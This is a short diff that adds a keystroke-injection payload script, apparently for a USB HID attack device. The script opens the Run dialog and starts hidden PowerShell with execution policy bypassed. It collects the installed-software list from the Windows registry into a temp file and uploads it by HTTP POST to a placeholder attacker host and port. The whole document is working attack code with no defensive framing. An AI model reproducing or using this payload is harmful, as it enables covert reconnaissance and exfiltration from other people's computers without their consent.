@@ -1,0 +1,10 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c
+STRING  "$o=$env:TEMP+'\ap.txt';$k='HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Uninstall\*';Get-I
+STRING temProperty
+STRING  $k|%{$_.DisplayName+' '+$_.DisplayVersion}|Out-File $o -Encoding utf8;$w=New-Object
+STRING  Net.WebClient;$w.UploadFile('http://#IP#:#PORT#/up','POST',$o)|Out-Null"
+ENTER
